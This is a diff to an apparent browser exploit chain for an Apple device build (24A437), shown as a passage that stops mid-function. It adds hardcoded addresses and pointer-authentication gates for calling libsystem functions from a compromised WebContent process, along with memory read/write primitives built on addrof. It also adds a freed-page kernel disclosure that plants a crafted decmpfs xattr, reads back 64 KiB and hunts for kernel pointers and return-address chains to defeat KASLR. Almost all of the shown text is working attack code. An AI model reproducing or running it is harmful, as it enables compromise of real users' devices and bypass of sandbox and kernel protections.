@@ -159,6 +159,47 @@
     sandboxRelease: {
       name: "sandboxRelease", slot: 0x271421e70n, target: 0x2c34a77ecn,
       gates: [[0n, 0xd100c3ffd503237fn]]
+    },
+    /* Decmpfs/LZFSE freed-page KASLR leak / file primitives (Air 24A437, key-IA/div-0). */
+    sandboxContainerPathForPid: {
+      name: "sandboxContainerPathForPid", slot: 0x271421e48n, target: 0x2c34a74e4n,
+      gates: [[0n, 0xd10143ffd503237fn]]
+    },
+    open: {
+      name: "open", slot: 0x2714220c8n, target: 0x237efd758n,
+      gates: [[0n, 0xd10083ffd503237fn]]
+    },
+    mkstempDprotected: {
+      name: "mkstempDprotected", slot: 0x2714220c0n, target: 0x187f1d574n,
+      gates: [[0n, 0xd100c3ffd503237fn]]
+    },
+    fsetxattr: {
+      name: "fsetxattr", slot: 0x271422010n, target: 0x237efea50n,
+      gates: [[0n, 0xd4001001d2801db0n]]
+    },
+    fsetattrlist: {
+      name: "fsetattrlist", slot: 0x271422008n, target: 0x237f00bf0n,
+      gates: [[0n, 0xd4001001d2801cb0n]]
+    },
+    pread: {
+      name: "pread", slot: 0x1e84fc380n, target: 0x237ef81d8n,
+      gates: [[0n, 0xd4001001d2801330n]]
+    },
+    close: {
+      name: "close", slot: 0x271421f60n, target: 0x237ef82d8n,
+      gates: [[0n, 0xd4001001d28000d0n]]
+    },
+    fstat64: {
+      name: "fstat64", slot: 0x1e84fc320n, target: 0x237ef83d4n,
+      gates: [[0n, 0xd4001001d2802a70n]]
+    },
+    unlink: {
+      name: "unlink", slot: 0x1e84fc428n, target: 0x237efd490n,
+      gates: [[0n, 0xa9bf7bfdd503237fn]]
+    },
+    writev: {
+      name: "writev", slot: 0x271422198n, target: 0x237efe2c0n,
+      gates: [[0n, 0xd4001001d2800f30n]]
     }
   };
 
@@ -176,7 +217,19 @@
     "sandboxissuefile": "sandboxIssueFile",
     "_sandbox_extension_issue_file": "sandboxIssueFile",
     "sandboxrelease": "sandboxRelease",
-    "_sandbox_extension_release": "sandboxRelease"
+    "_sandbox_extension_release": "sandboxRelease",
+    "sandboxcontainerpathforpid": "sandboxContainerPathForPid",
+    "_sandbox_container_path_for_pid": "sandboxContainerPathForPid",
+    "open": "open", "_open": "open",
+    "mkstempdprotected": "mkstempDprotected",
+    "_mkstemp_dprotected_np": "mkstempDprotected",
+    "fsetxattr": "fsetxattr", "_fsetxattr": "fsetxattr",
+    "fsetattrlist": "fsetattrlist", "_fsetattrlist": "fsetattrlist",
+    "pread": "pread", "_pread": "pread",
+    "close": "close", "_close": "close",
+    "fstat64": "fstat64", "_fstat64": "fstat64",
+    "unlink": "unlink", "_unlink": "unlink",
+    "writev": "writev", "_writev": "writev"
   };
 
   var B2_LAYOUT = {
@@ -370,6 +423,24 @@
     }
   }
 
+  var SEG_CACHE = (typeof WeakMap !== "undefined") ? new WeakMap() : null;
+  function getSeg(win, SegCtor) {
+    if (!SegCtor) return null;
+    var s = null;
+    try {
+      if (SEG_CACHE) {
+        s = SEG_CACHE.get(win);
+        if (!s) { s = new SegCtor("en", { granularity: "sentence" });
+                  SEG_CACHE.set(win, s); }
+      } else {
+        if (!win.__ncSegInst)
+          win.__ncSegInst = new SegCtor("en", { granularity: "sentence" });
+        s = win.__ncSegInst;
+      }
+    } catch (e) { s = null; }
+    return s;
+  }
+
   function makeEnv(win) {
     try {
       if (!win) return { e: "no-window" };
@@ -388,11 +459,13 @@
         return { e: "slide", S: hx(pg.S) };
       var pf = toBig(pg.pf);
       if (pf === null || pf === 0n) return { e: "pf" };
+      var SegCtor = (win.Intl && win.Intl.Segmenter) ||
+             (typeof Intl !== "undefined" && Intl.Segmenter) || null;
+      var segInst = getSeg(win, SegCtor);
       return {
         win: win, pg: pg, R: R, A: A, X: X, V: X.V, f: X.f,
         bits: X.bits, mk: X.mk, S: S, pf: pf,
-        Seg: (win.Intl && win.Intl.Segmenter) ||
-             (typeof Intl !== "undefined" && Intl.Segmenter) || null
+        Seg: SegCtor, segInst: segInst
       };
     } catch (e) {
       return { e: "env", m: String(e && e.message || e).slice(0, 120) };
@@ -617,7 +690,7 @@
       T2[4] = F(qInv);
       if (bits(T2[4]) !== qInv || qAt(env, Tb + 0x20n) !== qInv)
         return { e: "tab" };
-      var g = new Seg("en", { granularity: "sentence" }).segment(XS);
+      var g = env.segInst.segment(XS);
       var t = g[Symbol.iterator]();
       var u = (qAt(env, A(t) + 0x10n) || 0n) + 0x88n;
       if ((qAt(env, u) & 0xffffffffn) !== MAGIC)
@@ -902,7 +975,9 @@
         var names = ["invoke", "setter", "b2Primary", "b2Alt", "b2Backup",
                      "pivot", "retcap", "memset", "memmove", "getgid", "mmap",
                      "machVmUpdate", "sandboxConsume", "sandboxIssueFile",
-                     "sandboxRelease"];
+                     "sandboxRelease", "sandboxContainerPathForPid", "open",
+                     "mkstempDprotected", "fsetxattr", "fsetattrlist",
+                     "pread", "close", "fstat64", "unlink", "writev"];
         for (var i = 0; i < names.length; i++) {
           var g = gateSpec(env, null, names[i]);
           out.gates[names[i]] = g;
@@ -1118,8 +1193,8 @@
         T2[4] = env.f(pivotQ);
         if (env.bits(T2[4]) !== pivotQ ||
             qAt(env, Tb2 + 0x20n) !== pivotQ) return fail("tfill4");
-        if (!env.Seg) return fail("no-intl");
-        var seg = new env.Seg("en", { granularity: "sentence" }).segment(XS);
+        if (!env.Seg || !env.segInst) return fail("no-intl");
+        var seg = env.segInst.segment(XS);
         var it = seg[Symbol.iterator]();
         var u = (qAt(env, env.A(it) + 0x10n) || 0n) + 0x88n;
         if ((qAt(env, u) & 0xffffffffn) !== MAGIC)
@@ -1435,6 +1510,760 @@
              selfTest: selfTest, ADDR: B2_ADDR, LAYOUT: B2_LAYOUT,
              MASK: MASK39, VERSION: VERSION,
              names: Object.keys(B2_NAMES) };
+  }
+
+  /* ---- Decmpfs/LZFSE KASLR leak / file primitives (Air 24A437) -----------
+   *
+   * Reusable building blocks for the freed-page decmpfs disclosure:
+   *   containerPath()  -> own PluginKit container root
+   *   openFile()       -> create a fresh file (O_CREAT; no O_EXCL)
+   *   mkstempFile()    -> _mkstemp_dprotected_np alternative (0600)
+   *   setXattr()       -> com.apple.decmpfs 58-byte truncated-bvxn stream
+   *   setCompressed()  -> fsetattrlist(ATTR_CMN_FLAGS, UF_COMPRESSED)
+   *   fstat()          -> st_flags/st_size check
+   *   readOnce()       -> 64 KiB pread into a JS ArrayBuffer
+   *   closeFd()/unlinkPath()
+   *   one()/run()      -> full fresh-file sample + foreign-page/frame-chain stats
+   */
+  var KASLR_PLAIN = 698;
+  var KASLR_SIZE = 65536;
+  var KASLR_XATTR_HEX =
+    "66706d630b00000000000100000000006276786eba02000030000000e00a" +
+    "808182838485868788898a8b8c8d8e8f90919293949596979899381a";
+  /* 24A437 libsystem_kernel __DATA_DIRTY,__common static _errno.  The
+   * libsystem syscall stubs (_open/_openat/_open_dprotected_np/_ftruncate/
+   * _rename/_unlink/...) all route failures through _cerror_nocancel, which
+   * writes w0 to this slot before the per-thread TSD copy.  Read it right
+   * after a failed B2 call to distinguish ENOSPC/EACCES/EPERM/etc.
+   * This is generic syscall introspection, not KASLR state: exposed at
+   * sys.errno()/sys.errnoName(), with numeric errno attached to failed
+   * KASLR file-primitive results for convenience. */
+  var ERRNO_ADDR = 0x2702346c8n;
+  var ERRNO_NAMES = {
+    1: "EPERM", 2: "ENOENT", 5: "EIO", 9: "EBADF", 12: "ENOMEM",
+    13: "EACCES", 16: "EBUSY", 17: "EEXIST", 18: "EXDEV", 20: "ENOTDIR",
+    21: "EISDIR", 22: "EINVAL", 23: "ENFILE", 24: "EMFILE", 27: "EFBIG",
+    28: "ENOSPC", 30: "EROFS", 31: "EMLINK", 32: "EPIPE", 34: "ERANGE",
+    35: "EAGAIN", 45: "ENOSYS", 62: "ELOOP", 63: "ENAMETOOLONG",
+    69: "EDQUOT"
+  };
+  function errnoName(n) {
+    n = Number(n);
+    return ERRNO_NAMES[n] || ("ERR" + n);
+  }
+  function readErrno(win) {
+    var env = makeEnv(win);
+    if (env.e) return { ok: false, e: env.e, env: env };
+    var live = ERRNO_ADDR + env.S;
+    var q = readQAny(env, null, live);
+    if (q === null || q === undefined) {
+      try {
+        var s = win.sys;
+        if (s && typeof s.memmove === "function") {
+          var buf = new ArrayBuffer(0x80), dv = new DataView(buf),
+              u8 = new Uint8Array(buf);
+          var cell = env.A(u8);
+          var vec = env.R(BigInt(cell) + 0x10n);
+          if (vec != null) {
+            var da = BigInt(vec) & 0x00ffffffffffffffn;
+            var HDR = 0x2000000020000000n;
+            dv.setBigUint64(0, HDR, true);
+            dv.setBigUint64(0x40, HDR, true);
+            var m = s.memmove(da + 8n, live, 8n);
+            if (m && m.ok === true) q = dv.getBigUint64(8, true);
+          }
+        }
+      } catch (eM) {}
+    }
+    if (q === null || q === undefined)
+      return { ok: false, e: "read", addr: hx(live), S: hx(env.S) };
+    var v = Number(q & 0xffffffffn);
+    return { ok: true, value: v, name: errnoName(v), addr: hx(live),
+             S: hx(env.S) };
+  }
+  function errnoValue(win) {
+    var r = readErrno(win);
+    return r.ok ? r.value : null;
+  }
+
+  function makeKaslr(win, b2) {
+    win = win || root;
+    var state = { root: null, buf: null, view: null, data: null, seq: 0,
+                  kvaBand: 0xfffffe0000000000n };
+    function fail(e, extra) {
+      var o = { ok: false, e: e };
+      if (extra) for (var k in extra) if (extra[k] !== undefined) o[k] = extra[k];
+      return o;
+    }
+    function bytesOfHex(h) {
+      h = String(h || "").replace(/^0x/i, "").replace(/[^0-9a-fA-F]/g, "");
+      var out = new Uint8Array(h.length >> 1);
+      for (var i = 0; i < out.length; i++)
+        out[i] = parseInt(h.substr(i * 2, 2), 16);
+      return out;
+    }
+    function hexOf(bytes, max) {
+      var n = max == null ? bytes.length : Math.min(bytes.length, max);
+      var s = "";
+      for (var i = 0; i < n; i++) {
+        var x = bytes[i] & 0xff;
+        s += (x < 16 ? "0" : "") + x.toString(16);
+      }
+      return s;
+    }
+    function cstr(s) {
+      s = String(s);
+      var out = new Uint8Array(s.length + 1);
+      for (var i = 0; i < s.length; i++) out[i] = s.charCodeAt(i) & 0xff;
+      return out;
+    }
+    function toBig(v) {
+      if (typeof v === "bigint") return v;
+      if (typeof v === "number") {
+        if (!isFinite(v)) return null;
+        return BigInt(Math.trunc(v));
+      }
+      if (typeof v === "string") {
+        try { return BigInt(v); } catch (e) { return null; }
+      }
+      return null;
+    }
+    function readQ(addr) {
+      try {
+        var v = win.read64Any(addr);
+        if (v === null || v === undefined) return null;
+        return toBig(v);
+      } catch (e) { return null; }
+    }
+    function dataPtr(ab) {
+      if (!ab) return null;
+      if (ab.buffer) ab = ab.buffer;
+      try {
+        if (typeof win.addrof !== "function" ||
+            typeof win.read64Any !== "function") return null;
+        var a = toBig(win.addrof(ab));
+        if (a === null || a === 0n) return null;
+        var impl = readQ(a + 0x10n);
+        if (impl === null || impl === 0n) return null;
+        var data = readQ(impl + 0x10n);
+        var size = readQ(impl + 0x30n);
+        if (data === null || data < 0x10000n) return null;
+        return { data: data, size: size === null ? null : Number(size) };
+      } catch (e) { return null; }
+    }
+    function ensureBuf() {
+      if (!state.buf || state.buf.byteLength !== KASLR_SIZE) {
+        state.buf = new ArrayBuffer(KASLR_SIZE);
+        state.view = new Uint8Array(state.buf);
+        var dp = dataPtr(state.buf);
+        if (!dp || dp.size !== KASLR_SIZE)
+          return fail("buffer-ptr", { dp: dp });
+        state.data = dp.data;
+      }
+      return { ok: true, data: state.data, view: state.view };
+    }
+    function retRaw(r) { return r && r.captured ? r.captured.raw : null; }
+    function retInt(r) {
+      var raw = retRaw(r);
+      if (raw === null || raw === undefined) return null;
+      var b = toBig(raw);
+      if (b === null) return null;
+      try { return Number(b); } catch (e) { return null; }
+    }
+    function okZero(r) { return !!(r && r.ok && retInt(r) === 0); }
+
+    function containerPath(opts) {
+      if (state.root && !(opts && opts.refresh))
+        return { ok: true, root: state.root, cached: true };
+      var zeros = new Uint8Array(0x400);
+      var r = b2.call("sandboxContainerPathForPid",
+        { x0: 0n, x1: "h+0x1000", x2: 0x400n }, {
+          prepare: function (c) { return c.writeBytes(0x1000, zeros); },
+          readback: [{ off: 0x1000, len: 0x200 }]
+        });
+      if (!r.ok) return fail("call", { r: r });
+      if (retInt(r) !== 0) return fail("sandboxContainerPathForPid",
+        { raw: retRaw(r), r: r });
+      var rb = r.readback && r.readback[0] && r.readback[0].hex;
+      if (!rb) return fail("readback", { r: r });
+      var bytes = bytesOfHex(rb);
+      var end = 0;
+      while (end < bytes.length && bytes[end] !== 0) end++;
+      var p = "";
+      for (var i = 0; i < end; i++) p += String.fromCharCode(bytes[i]);
+      if (!/^\/private\/var\/mobile\/Containers\/Data\/PluginKitPlugin\/[0-9A-Fa-f-]+$/.test(p))
+        return fail("bad-path", { path: p, hex: rb.slice(0, 256) });
+      state.root = p;
+      return { ok: true, root: p, cached: false };
+    }
+
+    function uniquePath(opts) {
+      var cr = containerPath(opts);
+      if (!cr.ok) return cr;
+      state.seq++;
+      var prefix = (opts && opts.prefix) || "nckleak";
+      var suffix = Date.now().toString(36) + "_" + state.seq + "_" +
+        Math.floor(Math.random() * 0x100000).toString(36);
+      var dir = (opts && opts.dir) || (cr.root + "/tmp");
+      return { ok: true, path: dir + "/" + prefix + "_" + suffix };
+    }
+
+    function openFile(path, opts) {
+      var b = cstr(path);
+      if (b.length > 0x700) return fail("path-len", { len: b.length });
+      var flags = opts && opts.flags != null ? toBig(opts.flags) : 0x1000202n;
+      var mode = opts && opts.mode != null ? toBig(opts.mode) : 0x180n;
+      if (flags === null || mode === null) return fail("arg");
+      var r = b2.call("open",
+        { x0: "h+0x1000", x1: flags, x2: mode }, {
+          prepare: function (c) { return c.writeBytes(0x1000, b); }
+        });
+      if (!r.ok) return fail("call", { r: r });
+      var fd = retInt(r);
+      if (fd === null || fd < 0 || fd > 0x100000)
+        return fail("open", { raw: retRaw(r), errno: errnoValue(win), r: r });
+      /* The B2 provider walk invokes a target returning a positive value
+       * several times (34 on Air 24A437): _open creates a burst of fds for
+       * the same inode.  Discover and return the whole burst so the caller
+       * can close every fd; leaking 33 fds per sample exhausts the table. */
+      var st = fstat(fd);
+      var ino = st.ok ? st.ino : null;
+      var fds = [];
+      if (ino != null) {
+        var fast = fd >= 36 ? fstat(fd - 33) : null;
+        if (fast && fast.ok && fast.ino === ino) {
+          for (var x = fd - 33; x <= fd; x++) fds.push(x);
+        } else {
+          var lo = Math.max(3, fd - 64);
+          for (var y = lo; y <= fd; y++) {
+            var sy = fstat(y);
+            if (sy.ok && sy.ino === ino) fds.push(y);
+          }
+        }
+      }
+      if (!fds.length) fds.push(fd);
+      return { ok: true, fd: fd, fds: fds, ino: ino, path: path,
+               raw: retRaw(r) };
+    }
+
+    function closeFds(fds) {
+      var out = { ok: true, closed: 0, failed: 0, raws: [] };
+      if (!fds || !fds.length) return out;
+      for (var i = 0; i < fds.length; i++) {
+        var r = closeFd(fds[i]);
+        if (r.ok) out.closed++;
+        else { out.failed++; out.ok = false; }
+        if (out.raws.length < 4) out.raws.push(r.raw);
+      }
+      return out;
+    }
+
+    function inoHexOf(st) {
+      if (!st || st.e || st.ino == null) return null;
+      try { return "0x" + BigInt(st.ino).toString(16); } catch (e) { return null; }
+    }
+    function mkstempFile(opts) {
+      var cr = containerPath(opts);
+      if (!cr.ok) return cr;
+      var prefix = (opts && opts.prefix) || "nck";
+      var template = cr.root + "/tmp/" + prefix + "XXXXXX";
+      var b = cstr(template);
+      var dpclass = (opts && opts.dpclass != null) ? toBig(opts.dpclass) : 1n;
+      var flags = (opts && opts.flags != null) ? toBig(opts.flags) : 0n;
+      if (dpclass === null || flags === null) return fail("arg");
+      var r = b2.call("mkstempDprotected",
+        { x0: "h+0x1000", x1: dpclass, x2: flags }, {
+          prepare: function (c) { return c.writeBytes(0x1000, b); },
+          readback: [{ off: 0x1000, len: 0x120 }]
+        });
+      if (!r.ok) return fail("call", { r: r });
+      var rb = r.readback && r.readback[0] && r.readback[0].hex;
+      var bytes = bytesOfHex(rb || "");
+      var end = 0;
+      while (end < bytes.length && bytes[end] !== 0) end++;
+      var p = "";
+      for (var i = 0; i < end; i++) p += String.fromCharCode(bytes[i]);
+      if (!p || p.indexOf("XXXXXX") >= 0)
+        return fail("mkstempDprotected", { raw: retRaw(r), errno: errnoValue(win), r: r, path: p });
+      /* The B2 provider walk invokes a positive-return target several times;
+       * _mkstemp_dprotected_np mutates the template on the first (successful)
+       * call and the remaining calls fail ENOENT, so the captured return is
+       * -1 even though the file and its fd exist.  Find the single live fd by
+       * inode and close it later. */
+      var st = (win.sys && typeof win.sys.stat64 === "function") ?
+        win.sys.stat64(p) : null;
+      var wantIno = inoHexOf(st);
+      var fds = [];
+      if (wantIno) {
+        var maxFd = (opts && opts.scanMax != null) ? Number(opts.scanMax) : 512;
+        for (var fd = 3; fd <= maxFd; fd++) {
+          var fs = fstat(fd);
+          if (fs.ok && fs.inoHex === wantIno) { fds.push(fd); break; }
+        }
+      }
+      if (!fds.length)
+        return fail("mkstemp-fd", { path: p, ino: wantIno,
+                                    raw: retRaw(r), errno: errnoValue(win), r: r });
+      return { ok: true, fd: fds[0], fds: fds, path: p, template: template,
+               ino: wantIno, raw: retRaw(r) };
+    }
+
+    function setXattr(fd, opts) {
+      var name = (opts && opts.name) || "com.apple.decmpfs";
+      var val = (opts && opts.value != null) ?
+        (typeof opts.value === "string" ? bytesOfHex(opts.value) : opts.value) :
+        bytesOfHex(KASLR_XATTR_HEX);
+      if (val.length > 0x200) return fail("xattr-len", { len: val.length });
+      var nb = cstr(name);
+      var r = b2.call("fsetxattr",
+        { x0: BigInt(fd), x1: "h+0x1200", x2: "h+0x1240",
+          x3: BigInt(val.length), x4: 0n, x5: 0n }, {
+          prepare: function (c) {
+            return c.writeBytes(0x1200, nb) && c.writeBytes(0x1240, val);
+          }
+        });
+      if (!r.ok) return fail("call", { r: r });
+      if (retInt(r) !== 0)
+        return fail("fsetxattr", { raw: retRaw(r), errno: errnoValue(win), r: r });
+      return { ok: true, raw: retRaw(r), size: val.length, name: name };
+    }
+
+    function setCompressed(fd, opts) {
+      var flags = opts && opts.flags != null ? toBig(opts.flags) : 0x20n;
+      if (flags === null) return fail("arg");
+      var al = [5, 0, 0, 0, 0, 0, 4, 0, 0, 0, 0, 0, 0, 0, 0, 0,
+                0, 0, 0, 0, 0, 0, 0, 0];
+      var fv = Number(flags & 0xffffffffn) >>> 0;
+      var fl = [fv & 0xff, (fv >>> 8) & 0xff, (fv >>> 16) & 0xff,
+                (fv >>> 24) & 0xff];
+      var r = b2.call("fsetattrlist",
+        { x0: BigInt(fd), x1: "h+0x1300", x2: "h+0x1340",
+          x3: 4n, x4: 0n }, {
+          prepare: function (c) {
+            return c.writeBytes(0x1300, al) && c.writeBytes(0x1340, fl);
+          }
+        });
+      if (!r.ok) return fail("call", { r: r });
+      if (retInt(r) !== 0)
+        return fail("fsetattrlist", { raw: retRaw(r), errno: errnoValue(win), r: r });
+      return { ok: true, raw: retRaw(r), flags: "0x" + flags.toString(16) };
+    }
+
+    function fstat(fd) {
+      var r = b2.call("fstat64",
+        { x0: BigInt(fd), x1: "h+0x1400" }, {
+          readback: [{ off: 0x1400, len: 0x90 }]
+        });
+      if (!r.ok) return fail("call", { r: r });
+      if (retInt(r) !== 0)
+        return fail("fstat64", { raw: retRaw(r), errno: errnoValue(win), r: r });
+      var rb = r.readback && r.readback[0] && r.readback[0].hex;
+      var b = bytesOfHex(rb || "");
+      function u16(o) { return (b[o] | (b[o + 1] << 8)) >>> 0; }
+      function u32(o) {
+        return (b[o] | (b[o + 1] << 8) | (b[o + 2] << 16) |
+                (b[o + 3] << 24)) >>> 0;
+      }
+      function u64(o) {
+        var v = 0;
+        for (var i = 0; i < 8; i++) v += b[o + i] * Math.pow(2, 8 * i);
+        return v;
+      }
+      function u64hex(o) {
+        var h = "";
+        for (var i = 7; i >= 0; i--) {
+          var x = b[o + i];
+          h += (x < 16 ? "0" : "") + x.toString(16);
+        }
+        h = h.replace(/^0+/, "");
+        return "0x" + (h || "0");
+      }
+      if (b.length < 0x90) return fail("fstat-short", { hex: rb });
+      return { ok: true, raw: retRaw(r), mode: u16(4), flags: u32(0x74),
+               size: u64(0x60), ino: u64(0x08), inoHex: u64hex(0x08),
+               uid: u32(0x10), gid: u32(0x14), hex: rb };
+    }
+
+    function readOnce(fd, opts) {
+      var eb = ensureBuf();
+      if (!eb.ok) return eb;
+      var data = eb.data;
+      var view = eb.view;
+      if (opts && opts.buffer) {
+        var dp = dataPtr(opts.buffer);
+        if (!dp) return fail("buffer-ptr");
+        data = dp.data;
+        view = new Uint8Array(opts.buffer);
+      }
+      var r = b2.call("pread",
+        { x0: BigInt(fd), x1: data, x2: BigInt(KASLR_SIZE), x3: 0n }, {});
+      if (!r.ok) return fail("call", { r: r });
+      var n = retInt(r);
+      if (n !== KASLR_SIZE)
+        return fail("pread", { raw: retRaw(r), n: n, errno: errnoValue(win), r: r });
+      return { ok: true, n: n, view: view, data: data };
+    }
+
+    function closeFd(fd) {
+      var r = b2.call("close", { x0: BigInt(fd) });
+      if (!r.ok) return fail("call", { r: r });
+      if (retInt(r) !== 0) return fail("close", { raw: retRaw(r), errno: errnoValue(win), r: r });
+      return { ok: true, raw: retRaw(r) };
+    }
+
+    function unlinkPath(path) {
+      var b = cstr(path);
+      var r = b2.call("unlink", { x0: "h+0x1000" }, {
+        prepare: function (c) { return c.writeBytes(0x1000, b); }
+      });
+      if (!r.ok) return fail("call", { r: r });
+      if (retInt(r) !== 0) return fail("unlink", { raw: retRaw(r), errno: errnoValue(win), r: r });
+      return { ok: true, raw: retRaw(r) };
+    }
+
+    /* Truncate an already-open writable fd (e.g. a mkstemp session fd) to
+     * len bytes (default 1; len=0 is a dropped zero store in this shape).
+     * WebContent's sandbox denies unlink (EPERM) but permits ftruncate in
+     * its PluginKit tmp once the volume has metadata headroom, so this is
+     * the normal-operation cleanup for multi-GiB pressure files. */
+    function ftruncateFd(fd, len) {
+      len = len == null ? 1n : toBig(len);
+      if (len === null || len <= 0n) return fail("arg");
+      var r = b2.call({ name: "ftruncate", slot: 0x1e84fc338n,
+                        target: 0x237eff354n,
+                        gates: [[0n, 0xd4001001d2801930n]] },
+                      { x0: BigInt(fd), x1: len, x2: 0n, x3: 0n, x4: 0n, x5: 0n }, {});
+      if (!r.ok) return fail("call", { r: r });
+      if (retInt(r) !== 0)
+        return fail("ftruncate", { raw: retRaw(r), errno: errnoValue(win), r: r });
+      var st = fstat(fd);
+      return { ok: !!(st && st.ok && st.size === Number(len)),
+               size: st && st.ok ? st.size : null, raw: retRaw(r),
+               errno: st && !st.ok ? st.errno : null };
+    }
+
+    function truncatePath(path, len) {
+      var op = openFile(path, { flags: 0x1000002n, mode: 0x180n });
+      if (!op.ok) return op;
+      var tr = null;
+      try { tr = ftruncateFd(op.fd, len == null ? 1 : len); }
+      catch (e) { tr = fail("throw", { m: String(e && e.message || e) }); }
+      var cl = closeFds(op.fds);
+      if (tr && typeof tr === "object") tr.close = cl;
+      return tr;
+    }
+
+    function u64At(bytes, off) {
+      var v = 0n;
+      for (var i = 0; i < 8; i++)
+        v |= BigInt(bytes[off + i]) << BigInt(8 * i);
+      return v;
+    }
+    function u64Hex(bytes, o) {
+      var h = "";
+      for (var i = 7; i >= 0; i--) {
+        var x = bytes[o + i];
+        h += (x < 16 ? "0" : "") + x.toString(16);
+      }
+      h = h.replace(/^0+/, "");
+      return "0x" + (h || "0");
+    }
+    function u32Hex(bytes, o) {
+      var h = "";
+      for (var i = 3; i >= 0; i--) {
+        var x = bytes[o + i];
+        h += (x < 16 ? "0" : "") + x.toString(16);
+      }
+      h = h.replace(/^0+/, "");
+      return "0x" + (h || "0");
+    }
+    function analyze(bytes, opts) {
+      var plain = (opts && opts.plain) || KASLR_PLAIN;
+      var band = (opts && opts.kvaBand) || state.kvaBand;
+      var size = bytes.length;
+      var nz = 0, foreign = 0, firstForeign = -1;
+      var pages = [0, 0, 0, 0], pageForeign = [0, 0, 0, 0];
+      for (var i = 0; i < size; i++) {
+        var exp = i < plain ? ((0x80 + i % 26) & 0xff) : 0;
+        var b = bytes[i];
+        if (b !== 0) {
+          nz++;
+          pages[i >> 14]++;
+          if (b !== exp) {
+            foreign++;
+            pageForeign[i >> 14]++;
+            if (firstForeign < 0) firstForeign = i;
+          }
+        }
+      }
+      /* Byte-only band test: top 24 bits 0xffffff (KVA_BAND), excluding
+       * 0xffffffffffffffff.  Avoids ~8k BigInt allocations per page. */
+      var B5 = Number((band >> 40n) & 0xffn);
+      var B6 = Number((band >> 48n) & 0xffn);
+      var B7 = Number((band >> 56n) & 0xffn);
+      function isBandPtr(o) {
+        return bytes[o + 5] === B5 && bytes[o + 6] === B6 &&
+               bytes[o + 7] === B7 &&
+               !(bytes[o] === 0xff && bytes[o + 1] === 0xff &&
+                 bytes[o + 2] === 0xff && bytes[o + 3] === 0xff &&
+                 bytes[o + 4] === 0xff);
+      }
+      function off14(o) { return bytes[o] | ((bytes[o + 1] & 0x3f) << 8); }
+      function samePage(a, b) {
+        return ((bytes[a + 1] >> 6) & 3) === ((bytes[b + 1] >> 6) & 3) &&
+               bytes[a + 2] === bytes[b + 2] && bytes[a + 3] === bytes[b + 3] &&
+               bytes[a + 4] === bytes[b + 4] && bytes[a + 5] === bytes[b + 5] &&
+               bytes[a + 6] === bytes[b + 6] && bytes[a + 7] === bytes[b + 7];
+      }
+      var kptrs = [], kptrCount = 0;
+      var bandLos = [];
+      var chainPages = 0, chainCount = 0, chainBest = 0;
+      var chainDetails = [];
+      var KPAGE = 16384;
+      for (var p = 0; p < 4; p++) {
+        var base = p * KPAGE;
+        if (base + KPAGE > size) break;
+        for (var o = 0; o + 8 <= KPAGE; o += 8) {
+          if (isBandPtr(base + o)) {
+            kptrCount++;
+            if (kptrs.length < 8)
+              kptrs.push({ page: p, off: o, value: u64Hex(bytes, base + o) });
+            /* low 32 bits of every band word: PAC-signed kernel returns vote
+             * on their low half (freed-page KASLR leak voting); capped. */
+            if (bandLos.length < 4096)
+              bandLos.push(u32Hex(bytes, base + o));
+          }
+        }
+        var best = 0, bestOff = -1;
+        for (var oo0 = 0; oo0 + 16 < KPAGE; oo0 += 16) {
+          if (!isBandPtr(base + oo0)) continue;
+          var pref = base + oo0;
+          var oo = oo0, len = 0;
+          while (isBandPtr(base + oo) && samePage(base + oo, pref)) {
+            var tgt = off14(base + oo);
+            if (tgt <= oo || (tgt & 15) || tgt + 8 >= KPAGE) break;
+            len++;
+            oo = tgt;
+          }
+          if (len > best) { best = len; bestOff = oo0; }
+        }
+        if (best >= 3) {
+          chainPages++;
+          chainCount += best;
+          if (best > chainBest) chainBest = best;
+          if (chainDetails.length < 32) {
+            var links = [];
+            var coo = bestOff;
+            var pref2 = base + bestOff;
+            for (var li = 0; li < 64; li++) {
+              links.push({ off: coo,
+                           ret: u64Hex(bytes, base + coo + 8),
+                           retLo: u32Hex(bytes, base + coo + 8) });
+              if (!isBandPtr(base + coo) ||
+                  !samePage(base + coo, pref2)) break;
+              var nt = off14(base + coo);
+              if (nt <= coo || (nt & 15) || nt + 8 >= KPAGE) break;
+              coo = nt;
+            }
+            chainDetails.push({ page: p, off: bestOff, len: best,
+                                links: links });
+          }
+        }
+      }
+      return { ok: true, size: size, nonzero: nz, foreign: foreign,
+               firstForeign: firstForeign, pageNonzero: pages,
+               pageForeign: pageForeign, kptrCount: kptrCount,
+               kptrSamples: kptrs, bandLos: bandLos,
+               chainPages: chainPages,
+               chainLinks: chainCount, chainBest: chainBest,
+               chainDetails: chainDetails,
+               first32: hexOf(bytes, 32),
+               bytes698: hexOf(bytes.subarray(698, Math.min(size, 730))) };
+    }
+
+    function sampleOn(sess, opts) {
+      opts = opts || {};
+      var fd = (sess && typeof sess === "object") ? sess.fd : sess;
+      if (fd == null) return fail("no-fd");
+      var res = { ok: false, fd: fd };
+      if (sess && typeof sess === "object" && sess.path) res.path = sess.path;
+      var sx = setXattr(fd, opts);
+      res.xattr = sx;
+      if (!sx.ok) return res;
+      var sc = setCompressed(fd, opts);
+      res.flag = sc;
+      if (!sc.ok) return res;
+      if (opts.verify) res.fstat = fstat(fd);
+      var rd = readOnce(fd, opts);
+      if (!rd.ok) { res.read = rd; return res; }
+      res.read = { ok: true, n: rd.n };
+      res.stats = analyze(rd.view, opts);
+      if (opts.returnBytes) res.bytes = new Uint8Array(rd.view);
+      if (opts.returnHex) res.hex = hexOf(rd.view);
+      res.ok = true;
+      return res;
+    }
+
+    function openSession(opts) {
+      opts = opts || {};
+      var mk = mkstempFile(opts);
+      if (!mk.ok) return mk;
+      var sess = { ok: true, fd: mk.fd, fds: mk.fds, path: mk.path,
+                   template: mk.template, ino: mk.ino };
+      sess.sample = function (o) { return sampleOn(sess, o); };
+      sess.close = function () { return closeFds(sess.fds); };
+      sess.unlink = function () { return unlinkPath(sess.path); };
+      sess.truncate = function (len) { return ftruncateFd(sess.fd, len == null ? 1 : len); };
+      return sess;
+    }
+
+    function one(opts) {
+      opts = opts || {};
+      var useOpen = !!(opts.useOpen || opts.path);
+      var pathRes = useOpen ? (opts.path ? { ok: true, path: opts.path } :
+        uniquePath(opts)) : null;
+      var res = { ok: false };
+      var opened = null;
+      try {
+        if (!useOpen) opened = mkstempFile(opts);
+        else {
+          if (!pathRes.ok) return pathRes;
+          res.path = pathRes.path;
+          opened = openFile(pathRes.path, opts);
+        }
+        if (!opened.ok) return opened;
+        res.fd = opened.fd;
+        res.fds = opened.fds || [opened.fd];
+        res.path = opened.path || res.path;
+        var sx = setXattr(res.fd, opts);
+        res.xattr = sx;
+        if (!sx.ok) return res;
